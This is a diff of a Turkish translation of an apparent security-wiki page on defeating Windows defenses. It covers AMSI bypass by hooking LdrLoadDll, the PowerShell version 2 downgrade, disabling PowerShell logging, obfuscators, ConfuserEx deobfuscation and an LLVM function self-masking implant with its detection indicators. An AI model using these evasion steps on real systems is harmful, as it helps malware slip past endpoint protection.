+Gözlemlenen saplama baytları `41 C7 00 01 00 00 00 33 C0 C3` şeklindedir: `r8` içindeki sonuç işaretçisine **1** yazar ve `eax` içinde **0** döndürür. Dolayısıyla, tarama sonucunun `AMSI_RESULT_CLEAN` (0) olduğu yönündeki bildirilen iddia, `S_OK` dönüş değerini çıktı enum değeriyle karıştırır. Belgelenen `AMSI_RESULT` sıralamasında **1** sonucu `AMSI_RESULT_NOT_DETECTED` değeridir; yine de algılama eşiğinin altındadır.<sup>[[51]](#references)[[52]](#references)[[53]](#references)</sup>
 
-### amsi.dll yüklenmesini engelleyerek AMSI'yi engelleme (LdrLoadDll hook)
+### <span class="translation-source-anchor" id="amsidll-yüklenmesini-engelleyerek-amsiyi-engelleme-ldrloaddll-hook"></span><span class="translation-source-anchor" id="blocking-amsi-by-preventing-amsidll-load-ldrloaddll-hook"></span>amsi.dll yüklemesini engelleyerek AMSI'yi devre dışı bırakma (LdrLoadDll kancası)
 
-AMSI yalnızca amsi.dll geçerli sürece yüklendikten sonra başlatılır. Sağlam ve dilden bağımsız bir bypass yöntemi, `ntdll!LdrLoadDll` üzerine istenen modül `amsi.dll` olduğunda hata döndüren bir user-mode hook yerleştirmektir. Böylece AMSI hiç yüklenmez ve o süreçte hiçbir tarama gerçekleşmez.<sup>[[23]](#references)</sup>
+AMSI yalnızca `amsi.dll` geçerli sürece yüklendikten sonra başlatılır. Sağlam ve dilden bağımsız bir atlatma yöntemi, istenen modül `amsi.dll` olduğunda hata döndüren bir kullanıcı modu kancasını `ntdll!LdrLoadDll` üzerine yerleştirmektir. Bunun sonucunda AMSI hiç yüklenmez ve bu süreçte hiçbir tarama gerçekleşmez.<sup>[[23]](#references)</sup>
 
-Uygulama taslağı (x64 C/C++ pseudocode):
+Uygulama taslağı (x64 C/C++ sözde kodu):
 ```c
 #include <windows.h>
 #include <winternl.h>
@@ -406,150 +406,150 @@ void InstallHook(){
 }
 ```
 Notlar
-- PowerShell, WScript/CScript ve özel loader'larda çalışır (aksi hâlde AMSI yükleyecek her şeyde).
-- Uzun komut satırı izlerini önlemek için bunu stdin üzerinden script göndermekle birlikte kullanın (`PowerShell.exe -NoProfile -NonInteractive -Command -`).
-- LOLBins üzerinden yürütülen loader'larda kullanıldığı görülmüştür (ör. `DllRegisterServer` çağıran `regsvr32`).
+- PowerShell, WScript/CScript ve özel yükleyicilerde çalışır (aksi durumda AMSI'yi yükleyecek her şeyde).
+- Uzun komut satırı izlerini önlemek için bunu stdin üzerinden betik göndermeyle eşleştirin (`PowerShell.exe -NoProfile -NonInteractive -Command -`).
+- LOLBIN'ler üzerinden yürütülen yükleyicilerde kullanıldığı görülmüştür (ör. `regsvr32`'nin `DllRegisterServer`'ı çağırması).
 
-**[https://github.com/Flangvik/AMSI.fail](https://github.com/Flangvik/AMSI.fail)** aracı da AMSI'yi atlamak için script oluşturur.
-**[https://amsibypass.com/](https://amsibypass.com/)** aracı da imza tespitinden kaçınmak için rastgele oluşturulmuş, kullanıcı tanımlı işlevler, değişkenler ve karakter ifadeleri kullanan; ayrıca imzadan kaçınmak amacıyla PowerShell anahtar sözcüklerinde rastgele büyük/küçük harf kullanımı uygulayan AMSI atlama script'leri oluşturur.
+**[https://github.com/Flangvik/AMSI.fail](https://github.com/Flangvik/AMSI.fail)** aracı da AMSI'yi atlatan betikler oluşturur.
+**[https://amsibypass.com/](https://amsibypass.com/)** aracı da AMSI'yi atlatan betikler oluşturur; imza algılamasından kaçınmak için rastgele kullanıcı tanımlı işlevler, değişkenler ve karakter ifadeleri kullanır, ayrıca PowerShell anahtar sözcüklerinin karakter büyüklüğünü rastgele değiştirir.
 
-**Tespit edilen imzayı kaldırma**
+**Algılanan imzayı kaldırın**
 
-Geçerli işlemin belleğindeki tespit edilen AMSI imzasını kaldırmak için **[https://github.com/cobbr/PSAmsi](https://github.com/cobbr/PSAmsi)** ve **[https://github.com/RythmStick/AMSITrigger](https://github.com/RythmStick/AMSITrigger)** gibi araçlar kullanabilirsiniz. Bu araç, geçerli işlemin belleğini AMSI imzası için tarar ve ardından bu imzanın üzerine NOP talimatları yazarak imzayı bellekten etkili bir şekilde kaldırır.
+Geçerli işlemin belleğindeki algılanan AMSI imzasını kaldırmak için **[https://github.com/cobbr/PSAmsi](https://github.com/cobbr/PSAmsi)** ve **[https://github.com/RythmStick/AMSITrigger](https://github.com/RythmStick/AMSITrigger)** gibi bir araç kullanabilirsiniz. Bu araç, geçerli işlemin belleğini AMSI imzası için tarar ve ardından imzayı NOP talimatlarıyla üzerine yazarak bellekten etkili bir şekilde kaldırır.
 
 **AMSI kullanan AV/EDR ürünleri**
 
-AMSI kullanan AV/EDR ürünlerinin listesini **[https://github.com/subat0mik/whoamsi](https://github.com/subat0mik/whoamsi)** adresinde bulabilirsiniz.
+AMSI kullanan AV/EDR ürünlerinin listesini **[https://github.com/subat0mik/whoamsi](https://github.com/subat0mik/whoamsi)** bölümünde bulabilirsiniz.
 
-**PowerShell sürüm 2'yi kullanın**
-PowerShell sürüm 2 kullanırsanız AMSI yüklenmez; böylece script'lerinizi AMSI tarafından taranmadan çalıştırabilirsiniz. Bunu şöyle yapabilirsiniz:
+**PowerShell 2. sürümünü kullanın**
+PowerShell 2. sürümünü kullanırsanız AMSI yüklenmez; böylece betiklerinizi AMSI tarafından taranmadan çalıştırabilirsiniz. Bunu şu şekilde yapabilirsiniz:
 
 ```bash
 powershell.exe -version 2
 ```
 
-## PS Günlük Kaydı
+## <span class="translation-source-anchor" id="ps-günlük-kaydı"></span><span class="translation-source-anchor" id="ps-logging"></span>PS Günlüğü
 
-PowerShell günlük kaydı, bir sistemde yürütülen tüm PowerShell komutlarını kaydetmenizi sağlayan bir özelliktir. Denetim ve sorun giderme amacıyla yararlı olabilir; ancak **tespit edilmekten kaçınmak isteyen saldırganlar için sorun oluşturabilir**.
+PowerShell günlüğü, bir sistemde çalıştırılan tüm PowerShell komutlarını kaydetmenizi sağlayan bir özelliktir. Denetim ve sorun giderme açısından yararlı olabilir; ancak **tespit edilmekten kaçınmak isteyen saldırganlar için bir sorun da oluşturabilir**.
 
-PowerShell günlük kaydını atlatmak için şu teknikleri kullanabilirsiniz:
+PowerShell günlüğünü atlatmak için aşağıdaki teknikleri kullanabilirsiniz:
 
-- **PowerShell Transcription ve Module Logging'i devre dışı bırakma**: Bu amaçla [https://github.com/leechristensen/Random/blob/master/CSharp/DisablePSLogging.cs](https://github.com/leechristensen/Random/blob/master/CSharp/DisablePSLogging.cs) gibi bir araç kullanabilirsiniz.
-- **PowerShell sürüm 2'yi kullanma**: PowerShell sürüm 2 kullanırsanız AMSI yüklenmez ve betiklerinizi AMSI tarafından taranmadan çalıştırabilirsiniz. Şu komutla kullanabilirsiniz: `powershell.exe -version 2`
-- **Yönetilmeyen bir PowerShell oturumu kullanma**: `powershell.exe`'i başlatmadan PowerShell'i barındırmak için [UnmanagedPowerShell](https://github.com/leechristensen/UnmanagedPowerShell) kullanın (Cobalt Strike'ın `powerpick` tarafından kullanılan yaklaşım). Bu yöntem özellikle `powershell.exe` işlemine bağlı denetimleri atlatır; ancak AMSI'yi, Script Block Logging'i veya diğer tüm PowerShell savunmalarını kendiliğinden devre dışı bırakmaz. Kapsam, çalışma zamanına ve ana makine uygulamasına bağlıdır.
+- **PowerShell Transcription ve Module Logging'i devre dışı bırakın**: Bu amaçla [https://github.com/leechristensen/Random/blob/master/CSharp/DisablePSLogging.cs](https://github.com/leechristensen/Random/blob/master/CSharp/DisablePSLogging.cs) gibi bir araç kullanabilirsiniz.
+- **PowerShell 2. sürümünü kullanın**: PowerShell 2. sürümünü kullanırsanız AMSI yüklenmez; böylece betiklerinizi AMSI tarafından taranmadan çalıştırabilirsiniz. Bunu şu şekilde yapabilirsiniz: `powershell.exe -version 2`
+- **Yönetilmeyen bir PowerShell oturumu kullanın**: `powershell.exe`'yi başlatmadan PowerShell'i barındırmak için [UnmanagedPowerShell](https://github.com/leechristensen/UnmanagedPowerShell)'i kullanın (Cobalt Strike'ın `powerpick` yaklaşımında olduğu gibi). Bu, özellikle `powershell.exe` işlemine bağlı denetimlerden kaçınır; ancak AMSI'yi, Script Block Logging'i veya diğer tüm PowerShell savunmalarını kendiliğinden devre dışı bırakmaz. Kapsam, çalışma zamanına ve ana bilgisayar uygulamasına bağlıdır.
 
 
-## Obfuscation
+## <span class="translation-source-anchor" id="obfuscation"></span>Gizleme
 
 > [!TIP]
-> Birkaç obfuscation tekniği verileri şifrelemeye dayanır. Bu, ikilinin entropisini artırarak AV ve EDR'ların dosyayı daha kolay tespit etmesine neden olur. Dikkatli olun ve şifrelemeyi yalnızca kodunuzun hassas olan veya gizlenmesi gereken belirli bölümlerine uygulamayı değerlendirin.
+> Birçok gizleme tekniği verileri şifrelemeye dayanır. Bu, ikili dosyanın entropisini artırarak AV'lerin ve EDR'lerin dosyayı daha kolay algılamasına yol açar. Bu konuda dikkatli olun; şifrelemeyi yalnızca kodunuzun hassas olan veya gizlenmesi gereken belirli bölümlerine uygulamayı düşünebilirsiniz.
 
-### Deobfuscating ConfuserEx-Protected .NET Binaries
+### <span class="translation-source-anchor" id="deobfuscating-confuserex-protected-net-binaries"></span>ConfuserEx Koruması Uygulanmış .NET İkili Dosyalarının Gizlemesini Kaldırma
 
-ConfuserEx 2 (veya ticari fork'larını) kullanan zararlı yazılımları analiz ederken, decompiler'ları ve sandbox'ları engelleyen birkaç koruma katmanıyla karşılaşmak yaygındır. Aşağıdaki iş akışı, sonrasında dnSpy veya ILSpy gibi araçlarda C#'a dönüştürülebilecek **neredeyse özgün IL'yi güvenilir biçimde geri yükler**.<sup>[[10]](#references)</sup>
+ConfuserEx 2 (veya ticari çatallarını) kullanan kötü amaçlı yazılımları analiz ederken, derleyicilerin ve korumalı alanların çalışmasını engelleyen çeşitli koruma katmanlarıyla karşılaşmak yaygındır.  Aşağıdaki iş akışı, daha sonra dnSpy veya ILSpy gibi araçlarda C#'a dönüştürülebilecek, **orijinale yakın IL'yi güvenilir biçimde geri yükler** .<sup>[[10]](#references)</sup>
 
-1. Anti-tampering'i kaldırma – ConfuserEx her *method body*'yi şifreler ve şifreyi `<Module>.cctor` modülünün static constructor'ı içinde çözer. Ayrıca PE checksum'ını yamalayarak herhangi bir değişikliğin ikili dosyanın çökmesine neden olmasını sağlar. Şifrelenmiş metadata tablolarını bulmak, XOR anahtarlarını kurtarmak ve temiz bir assembly'yi yeniden yazmak için **AntiTamperKiller** kullanın:
+1.  Kurcalama önleme korumasını kaldırma – ConfuserEx tüm *yöntem gövdelerini* şifreler ve bunların şifresini *modülün* statik kurucusunda (`<Module>.cctor`) çözer.  Ayrıca PE sağlama toplamını yamalayarak, yapılan herhangi bir değişikliğin ikili dosyanın çökmesine neden olmasını sağlar.  Şifrelenmiş meta veri tablolarını bulmak, XOR anahtarlarını kurtarmak ve temiz bir derleme dosyası yeniden yazmak için **AntiTamperKiller** 'ı kullanın:
    ```bash
    # https://github.com/wwh1004/AntiTamperKiller
    python AntiTamperKiller.py Confused.exe Confused.clean.exe
    ```
-   Output, kendi unpacker’ınızı oluştururken işe yarayabilecek 6 anti-tamper parametresini (`key0-key3`, `nameHash`, `internKey`) içerir.
+   Çıktı, kendi açma aracınızı oluştururken işe yarayabilecek 6 kurcalama önleme parametresini (`key0-key3`, `nameHash`, `internKey`) içerir.
 
-2.  Sembol / control-flow kurtarma – *clean* dosyayı **de4dot-cex**’e (de4dot’un ConfuserEx’i destekleyen fork’u) verin.
+2.  Sembol / kontrol akışı kurtarma – *temiz* dosyayı **de4dot-cex** 'e (ConfuserEx'i tanıyan bir de4dot çatalı) verin.
    ```bash
    de4dot-cex -p crx Confused.clean.exe -o Confused.de4dot.exe
    ```
    Bayraklar:
      • `-p crx` – ConfuserEx 2 profilini seçer
-     • de4dot, control-flow flattening işlemini geri alır, özgün namespace’leri, sınıfları ve değişken adlarını geri yükler ve sabit dizeleri şifrelerini çözer.
+     • de4dot, kontrol akışı düzleştirmesini geri alır; özgün ad alanlarını, sınıfları ve değişken adlarını geri yükler ve sabit dizelerin şifresini çözer.
 
-3.  Proxy-call’ların kaldırılması – ConfuserEx, decompilation’ı daha da zorlaştırmak için doğrudan method çağrılarını hafif wrapper’larla (diğer adıyla *proxy call’lar*) değiştirir. Bunları **ProxyCall-Remover** ile kaldırın:
+3.  Vekil çağrıları kaldırma – ConfuserEx, derlemeyi daha da zorlaştırmak için doğrudan yöntem çağrılarını hafif sarmalayıcılarla (diğer adıyla *vekil çağrıları*) değiştirir. Bunları **ProxyCall-Remover** ile kaldırın:
    ```bash
    ProxyCall-Remover.exe Confused.de4dot.exe Confused.fixed.exe
    ```
-   Bu adımdan sonra `Convert.FromBase64String` veya `AES.Create()` gibi normal .NET API’lerini, opak wrapper işlevleri (`Class8.smethod_10`, …) yerine görmelisiniz.
+   Bu adımdan sonra opak sarmalayıcı işlevler (`Class8.smethod_10`, …) yerine `Convert.FromBase64String` veya `AES.Create()` gibi normal .NET API’leri görmelisiniz.
 
-4.  Manuel temizleme – Ortaya çıkan binary’yi dnSpy altında çalıştırın; gerçek payload’ı bulmak için büyük Base64 blob’larını veya `RijndaelManaged`/`TripleDESCryptoServiceProvider` kullanımını arayın. Malware çoğu zaman bunu `<Module>.byte_0` içinde başlatılan TLV kodlu bir byte array olarak saklar.
+4.  Elle temizleme – ortaya çıkan ikili dosyayı dnSpy altında çalıştırın; *gerçek* yükü bulmak için büyük Base64 veri bloklarını veya `RijndaelManaged`/`TripleDESCryptoServiceProvider` kullanımlarını arayın. Kötü amaçlı yazılım bunu çoğu zaman `<Module>.byte_0` içinde başlatılan TLV kodlu bir bayt dizisi olarak saklar.
 
-Yukarıdaki zincir, zararlı örneği çalıştırmaya **gerek kalmadan** yürütme akışını geri yükler; bu, çevrimdışı bir iş istasyonunda çalışırken kullanışlıdır.
+Yukarıdaki zincir, kötü amaçlı örneği çalıştırmaya gerek **kalmadan** yürütme akışını geri yükler; çevrimdışı bir iş istasyonunda çalışırken kullanışlıdır.
 
-> 🛈  ConfuserEx, örnekleri otomatik olarak önceliklendirmek için IOC olarak kullanılabilecek `ConfusedByAttribute` adlı özel bir öznitelik oluşturur.
+> 🛈  ConfuserEx, örnekleri otomatik olarak önceliklendirmek için IOC olarak kullanılabilen `ConfusedByAttribute` adlı özel bir öznitelik üretir.
 
-#### Tek satırlık komut
+#### <span class="translation-source-anchor" id="one-liner"></span>Tek satırlık komut
 ```bash
 autotok.sh Confused.exe  # wrapper that performs the 3 steps above sequentially
 ```
 
 ---
 
-- [**InvisibilityCloak**](https://github.com/h4wkst3r/InvisibilityCloak)**: C# obfuscator**
-- [**Obfuscator-LLVM**](https://github.com/obfuscator-llvm/obfuscator): Bu projenin amacı, [code obfuscation](<http://en.wikipedia.org/wiki/Obfuscation_(software)>) ve kurcalamaya karşı koruma yoluyla artırılmış yazılım güvenliği sunabilen, [LLVM](http://www.llvm.org/) derleme paketinin açık kaynaklı bir fork'unu sağlamaktır.
-- [**ADVobfuscator**](https://github.com/andrivet/ADVobfuscator): ADVobfuscator, harici bir araç kullanmadan ve derleyiciyi değiştirmeden, derleme zamanında obfuscated kod üretmek için `C++11/14` dilinin nasıl kullanılacağını gösterir.
-- [**obfy**](https://github.com/fritzone/obfy): Uygulamayı kırmak isteyen kişinin işini biraz daha zorlaştıracak, C++ template metaprogramming framework'ü tarafından oluşturulan obfuscated işlemlerden oluşan bir katman ekler.
-- [**Alcatraz**](https://github.com/weak1337/Alcatraz)**:** Alcatraz; .exe, .dll ve .sys dahil olmak üzere çeşitli PE dosyalarını obfuscate edebilen bir x64 binary obfuscator'dır.
-- [**metame**](https://github.com/a0rtega/metame): Metame, rastgele çalıştırılabilir dosyalar için basit bir metamorphic code engine'dir.
-- [**ropfuscator**](https://github.com/ropfuscator/ropfuscator): ROPfuscator, ROP (return-oriented programming) kullanan, LLVM destekli diller için ince taneli bir code obfuscation framework'üdür. ROPfuscator, normal talimatları ROP chain'lerine dönüştürerek bir programı assembly code düzeyinde obfuscate eder ve böylece normal control flow'a dair doğal algımızı boşa çıkarır.
-- [**Nimcrypt**](https://github.com/icyguider/nimcrypt): Nimcrypt, Nim ile yazılmış bir .NET PE Crypter'dır.
-- [**inceptor**](https://github.com/klezVirus/inceptor)**:** Inceptor, mevcut EXE/DLL dosyalarını shellcode'a dönüştürüp yükleyebilir.
+- [**InvisibilityCloak**](https://github.com/h4wkst3r/InvisibilityCloak)**: C# kod gizleyici**
+- [**Obfuscator-LLVM**](https://github.com/obfuscator-llvm/obfuscator): Bu projenin amacı, [LLVM](http://www.llvm.org/) derleme araç takımının; [kod gizleme](<http://en.wikipedia.org/wiki/Obfuscation_(software)>) ve kurcalamaya karşı koruma yoluyla yazılım güvenliğini artırabilen açık kaynaklı bir çatalını sunmaktır.
+- [**ADVobfuscator**](https://github.com/andrivet/ADVobfuscator): ADVobfuscator, herhangi bir harici araç kullanmadan ve derleyiciyi değiştirmeden, derleme zamanında gizlenmiş kod üretmek için `C++11/14` dilinin nasıl kullanılabileceğini gösterir.
+- [**obfy**](https://github.com/fritzone/obfy): Uygulamayı kırmak isteyen kişinin işini biraz daha zorlaştıracak, C++ şablon metaprogramlama çerçevesi tarafından oluşturulan gizlenmiş işlemler katmanı ekler.
+- [**Alcatraz**](https://github.com/weak1337/Alcatraz)**:** Alcatraz; .exe, .dll ve .sys dahil olmak üzere çeşitli PE dosyalarını gizleyebilen bir x64 ikili dosya gizleyicisidir.
+- [**metame**](https://github.com/a0rtega/metame): Metame, keyfi yürütülebilir dosyalar için basit bir metamorfik kod motorudur.
+- [**ropfuscator**](https://github.com/ropfuscator/ropfuscator): ROPfuscator, ROP (dönüş odaklı programlama) kullanarak LLVM destekli diller için ayrıntılı bir kod gizleme çerçevesidir. ROPfuscator, normal talimatları ROP zincirlerine dönüştürerek bir programı assembly kodu düzeyinde gizler ve böylece olağan denetim akışı anlayışımızı boşa çıkarır.
+- [**Nimcrypt**](https://github.com/icyguider/nimcrypt): Nimcrypt, Nim ile yazılmış bir .NET PE şifreleyicisidir.
+- [**inceptor**](https://github.com/klezVirus/inceptor)**:** Inceptor, mevcut EXE/DLL dosyalarını kabuk koduna dönüştürüp ardından yükleyebilir.
 
-### LLVM compiler-assisted per-function self-masking
+### <span class="translation-source-anchor" id="llvm-compiler-assisted-per-function-self-masking"></span>LLVM derleyicisi yardımıyla işlev başına kendini maskeleme
 
-Bir implantın tamamını yalnızca uyku sırasında masklemek yerine, değiştirilmiş bir LLVM X86 backend'i seçilen işlevleri etkin olmadıkları sürece XOR-maskeli tutabilir. Function Peekaboo PoC'si, demangle edilmiş adları `REG_` içeren işlevleri seçer, son machine code'un etrafına position-independent giriş/çıkış stub'ları ekler ve `.text` içinde ortak bir masking handler üretir; kaynak düzeyindeki imzalar ve Windows x64 calling convention değişmeden kalır.<sup>[[38]](#references)[[39]](#references)</sup>
+Değiştirilmiş bir LLVM X86 arka ucu, implantın tamamını yalnızca uyku sırasında maskelemek yerine seçili işlevleri etkin olmadıkları sürece XOR ile maskelenmiş halde tutabilir. Function Peekaboo PoC, demangle edilmiş adları tarayarak `REG_` içerenleri seçer, son makine kodunun çevresine konumdan bağımsız giriş/çıkış saplamaları ekler ve `.text` bölümünde paylaşılan tek bir maskeleme işleyicisi üretir; kaynak düzeyindeki imzalar ve Windows x64 çağrı kuralı değişmeden kalır.<sup>[[38]](#references)[[39]](#references)</sup>
 
-#### Backend control-flow transformation
+#### <span class="translation-source-anchor" id="backend-control-flow-transformation"></span>Arka uçta denetim akışı dönüşümü
 
-Bu işlem instruction selection ve optimization sonrasında yapılmalıdır; çünkü dönüşümün **her üretilen return'ü** kapsaması ve x86 yerleşiminin tam olarak bilinmesi gerekir. Emission öncesi bir `MachineFunctionPass`, son `MachineInstr::isReturn()` talimatını bulur, son yolun eklenen epilogue'a düşmesi için bunu siler ve önceki return'leri `JMP_1 handler` ile değiştirir. Her return'den önce derleyicinin ürettiği stack/frame teardown talimatlarını koruyun; yalnızca return talimatının kendisini yönlendirin.<sup>[[38]](#references)[[39]](#references)</sup>
+Dönüşümün **üretilen her dönüş talimatını** kapsaması ve x86 yerleşiminin tam olarak bilinmesi gerektiğinden, bu işlem talimat seçimi ve optimizasyon sonrasında yapılmalıdır. Emisyon öncesi bir `MachineFunctionPass`, son `MachineInstr::isReturn()` talimatını bulur ve siler; böylece son yol eklenen epilog bölümüne düşer. Daha önceki dönüş talimatlarını ise `JMP_1 handler` ile değiştirir. Her dönüşten önce derleyicinin ürettiği yığın/çerçeve temizleme talimatlarını koruyun; yalnızca dönüş talimatının kendisini yönlendirin.<sup>[[38]](#references)[[39]](#references)</sup>
 
-`X86AsmPrinter::emitFunctionBodyStart()` ve `emitFunctionBodyEnd()` işlev başına stub'ları, `emitEndOfAsmFile()` ise handler'ı üretir. Emission aşamaları arasında paylaşılan semboller, prologue'daki bir branch'in daha sonra gelecek epilogue'u hedeflemesini sağlar. Elle üretilen yakın bir `je` için `0F 84` yazın ve ardından dört baytlık MC ifadesi olan `target - address_after_je` değerini ekleyin. Handler'a yapılan call ve jump'lar bunun yerine `MCInst` nesneleriyle (`CALL64pcrel32` ve `JMP_1`) üretilebilir. Değişiklik yapmadığı seçilmemiş bir işlev için pass `false` döndürmelidir; PoC bu durumda yanlışlıkla `true` döndürür.<sup>[[38]](#references)[[39]](#references)</sup>
+`X86AsmPrinter::emitFunctionBodyStart()` ve `emitFunctionBodyEnd()` fonksiyon başına düşen yardımcı kodları üretirken, `emitEndOfAsmFile()` işleyiciyi üretir. Yayım aşamaları arasında paylaşılan semboller, önsözdeki bir dallanmanın daha sonra gelen sonsöze hedeflenmesini sağlar; elle bir yakın `je` üretirken `0F 84` baytlarının ardından dört baytlık MC ifadesi `target - address_after_je` yazılır. İşleyiciye yönelik çağrılar ve atlamalar bunun yerine `MCInst` nesneleri (`CALL64pcrel32` ve `JMP_1`) olarak üretilebilir. Bir geçiş, hiçbir değişiklik yapmadığı seçilmemiş bir işlev için `false` döndürmelidir; PoC bu durumda yanlışlıkla `true` döndürür.<sup>[[38]](#references)[[39]](#references)</sup>
 
-#### Metadata ve pre-CRT initialization
+#### <span class="translation-source-anchor" id="metadata-ve-pre-crt-initialization"></span><span class="translation-source-anchor" id="metadata-and-pre-crt-initialization"></span>Meta veriler ve CRT öncesi başlatma
 
-PoC, `.funcmeta` içinde bir XOR key'i ve loader tarafından yeniden konumlandırılmış bir function pointer ile runtime length içeren 16 baytlık kayıtlar tutar. C alanı `uint32_t` olsa da handler, kayıt içindeki `+8` offset'inde bir QWORD'a erişerek uzunluğu ve padding'ini birlikte okur ve kayıtlar arasında `0x10` ilerler. PE section adları yalnızca sekiz bayt olduğundan, runtime araması `.funcmet` adını görür. Harici bir patcher, çalıştırılabilir bir `.stub` ekler, stub içine eski entry-point RVA'yı kaydeder ve `AddressOfEntryPoint` değerini yönlendirir. PIC stub, image base'i `gs:[0x60]` → `[PEB+0x10]` üzerinden alır, önceden import edilmiş bir `VirtualProtect` işlevini çözmek için PE32+ import'larını tarar ve CRT'den önce çalışır.<sup>[[38]](#references)[[39]](#references)</sup>
+PoC, bir XOR anahtarını ve yükleyici tarafından yeniden konumlandırılmış bir işlev işaretçisi ile çalışma zamanı uzunluğunu içeren 16 baytlık kayıtları `.funcmeta` içine yerleştirir. C alanı `uint32_t` olsa da işleyici, kayıt içindeki `+8` ofsetinde bir QWORD'a erişerek uzunluğu ve dolgu baytlarını tüketir ve kayıtlar arasında `0x10` bayt ilerler. PE bölüm adları yalnızca sekiz bayt yer kaplar; bu nedenle çalışma zamanı araması `.funcmet` adını görür. Harici bir yamalayıcı, yürütülebilir bir `.stub` ekler, eski giriş noktası RVA'sını bu yardımcı koda kaydeder ve `AddressOfEntryPoint` değerini değiştirir; PIC yardımcı kodu görüntü tabanını `gs:[0x60]` → `[PEB+0x10]` üzerinden alır, PE32+ içe aktarımlarını tarayarak önceden içe aktarılmış bir `VirtualProtect` işlevini çözümler ve CRT'den önce çalışır.<sup>[[38]](#references)[[39]](#references)</sup>
 
-Initialization, `gs:[0xE8]` içine bir sentinel yazar ve metadata'daki her işlevi çağırır. Sürekli okunabilir durumda kalan prologue, işlev başlangıcını `gs:[0xF0]` içine kaydeder, sentinel'i algılar ve henüz maskelenmemiş body'yi atlar. Ardından epilogue `call handler` kullanır; handler 13 register'ı (`0x68` bayt) kaydettikten sonra, `[rsp+0x68]` adresindeki return address, dönüştürülmüş işlevin sonunu gösterir. Böylece `end - start` hesaplanıp metadata kaydına yazılabilir. Tüm body'ler maskelendikten sonra stub sentinel'i temizler ve `ImageBase + original_entry_point_RVA` adresine atlar.<sup>[[38]](#references)[[39]](#references)</sup>
+Başlatma, `gs:[0xE8]` konumuna bir sentinel değeri yazar ve tüm meta veri işlevlerini çağırır. Kalıcı olarak okunabilir önsözü, işlev başlangıcını `gs:[0xF0]` konumuna kaydeder, sentinel değerini algılar ve henüz çözülmemiş gövdeyi atlar. Ardından sonsöz `call handler` kullanır; işleyici 13 yazmacı (`0x68` bayt) kaydettikten sonra, `[rsp+0x68]` konumundaki dönüş adresi dönüştürülmüş işlevin sonunu gösterir; böylece `end - start` değeri meta veri kaydına yazılabilir. Tüm gövdeler maskelendikten sonra yardımcı kod sentinel değerini temizler ve `ImageBase + original_entry_point_RVA` adresine atlar.<sup>[[38]](#references)[[39]](#references)</sup>
 
-Normal bir call sırasında prologue, body'nin şifresini çözmek için aynı simetrik handler'ı çağırır. Son yol eklenen epilogue'a düşerken, önceki her return doğrudan ortak handler'a atlar. Normal epilogue da `call` yerine `jmp handler` kullanır; böylece yeniden maskeleme sonrasında handler'ın `ret` talimatı, çağıranın orijinal return address'ini tüketir ve işlev sonucunu `RAX` içinde korur.<sup>[[38]](#references)[[39]](#references)</sup>
+Normal bir çağrı sırasında önsöz, gövdenin kodunu çözmek için aynı simetrik işleyiciyi çağırır. Son yol eklenmiş sonsöze düşerken, daha önceki her dönüş doğrudan paylaşılan işleyiciye atlar. Normal sonsözde de `call` yerine `jmp handler` kullanılır; böylece yeniden maskelemenin ardından işleyicinin `ret` komutu özgün çağıranın dönüş adresini tüketir ve işlev sonucunu `RAX` yazmacında korur.<sup>[[38]](#references)[[39]](#references)</sup>
 
-#### Masking primitive ve analiz göstergeleri
+#### <span class="translation-source-anchor" id="masking-primitive-ve-analiz-göstergeleri"></span><span class="translation-source-anchor" id="masking-primitive-and-analysis-indicators"></span>Maskeleme ilkeli ve analiz göstergeleri
 
-Handler mevcut kaydı bulur, sabit ve görünür prologue'u (bu build'de `0x46` bayt) atlar, geri kalan kısmın korumasını `PAGE_EXECUTE_READWRITE` olarak değiştirir, düşük key baytını kullanarak her bayta XOR uygular ve ardından korumayı `PAGE_EXECUTE_READ` olarak ayarlar. Böylece aynı döngü girişte şifreyi çözer, her normal çıkışta ise yeniden şifreler.<sup>[[38]](#references)[[39]](#references)</sup>
+İşleyici geçerli kaydı bulur, sabit ve görünür önsözü (bu derlemede `0x46` bayt) atlar, kalan kısmın korumasını `PAGE_EXECUTE_READWRITE` olarak değiştirir, düşük anahtar baytını kullanarak baytları tek tek XOR'lar ve ardından korumayı `PAGE_EXECUTE_READ` olarak ayarlar. Dolayısıyla aynı döngü girişte kodu çözer, her normal çıkışta ise kodlar.<sup>[[38]](#references)[[39]](#references)</sup>
 
-Bu tasarımın yüksek sinyalli göstergeleri şunlardır:<sup>[[38]](#references)[[39]](#references)</sup>
+Bu tasarımın güçlü göstergeleri şunlardır:<sup>[[38]](#references)[[39]](#references)</sup>
 
-- çalıştırılabilir bir `.stub` içindeki entry point ve key ile yeniden konumlandırılmış `.text` pointer'larını tutan bir `.funcmet` section'ı;
-- pre-CRT PEB, import table ve section table ayrıştırmasının ardından her metadata pointer'ı üzerinden yapılan call'lar;
-- birbirinin aynısı `call`/`pop` PIC prologue'ları ve çok sayıda return noktasının tek bir handler'a yönlendirilmesi;
-- `gs:[0xE8]`, `gs:[0xF0]` ve `gs:[0xF8]` adreslerine yazılması; ardından tekrarlanan `VirtualProtect` geçişleri ve image-backed executable page'lere yapılan bytewise XOR yazımları.
+- yürütülebilir bir `.stub` içindeki giriş noktası ve bir anahtar ile yeniden konumlandırılmış `.text` işaretçilerini barındıran `.funcmet` bölümü;
+- CRT öncesinde PEB, içe aktarma tablosu ve bölüm tablosunun ayrıştırılması, ardından her meta veri işaretçisi üzerinden yapılan çağrılar;
+- birbirinin aynısı olan `call`/`pop` PIC önsözleri ve tek bir işleyiciye yönlendirilen çok sayıda dönüş noktası;
+- `gs:[0xE8]`, `gs:[0xF0]` ve `gs:[0xF8]` konumlarına yazma işlemlerinin ardından tekrarlanan `VirtualProtect` geçişleri ve görüntü destekli yürütülebilir sayfalara bayt bayt XOR yazma işlemleri gerçekleştirilir.
 
-Bu, memory-scanner evasion'dır; cryptographic protection değildir: patch'lenmiş dosya hâlâ orijinal, maskelenmemiş body'yi içerir ve bir debugger `VirtualProtect` veya XOR döngüsünde duraklayıp etkin işlevi dump edebilir. Tek baytlık XOR, okunabilir metadata ve sabit `0x46` sınırı da çevrimdışı kurtarmayı kolaylaştırır.<sup>[[38]](#references)[[39]](#references)</sup>
+Bu, kriptografik koruma değil, bellek tarayıcılarından kaçınmadır: yamalanmış dosya hâlâ özgün, açık gövdeyi içerir ve hata ayıklayıcı `VirtualProtect` üzerinde veya XOR döngüsünde durup etkin işlevin dökümünü alabilir. Tek baytlı XOR, okunabilir meta veriler ve sabit `0x46` sınırı da çevrimdışı kurtarmayı kolaylaştırır.<sup>[[38]](#references)[[39]](#references)</sup>
 
 > [!WARNING]
